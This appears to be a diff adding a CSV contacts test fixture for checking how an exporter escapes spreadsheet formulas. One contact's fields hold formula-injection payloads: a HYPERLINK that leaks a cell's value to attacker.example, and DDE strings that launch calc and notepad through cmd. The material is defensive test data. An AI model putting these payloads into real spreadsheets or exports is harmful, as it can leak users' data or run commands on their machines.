@@ -1,0 +1,2 @@
+﻿First Name,Last Name,Middle Name,Name Prefix,Name Suffix,Full Name,Nickname,Email 1,Email 1 Type,Phone 1,Phone 1 Type,Phone 2,Phone 2 Type,Company,Department,Job Title,Role,Birthday,Anniversary,Notes,Categories,UID
+Eve,"'=HYPERLINK(""http://attacker.example?leak=""&A1,""Click"")",,,,'=1+1,,'@SUM(1+1)*cmd|' /C calc'!A0,,'+33 1 23 45 67 89,cell,'+1+1,work,'=cmd|' /C notepad'!A0,,'＝1+1,'=1+1,,,'-2+3+cmd|' /C calc'!A0,"Safe, =Unsafe",
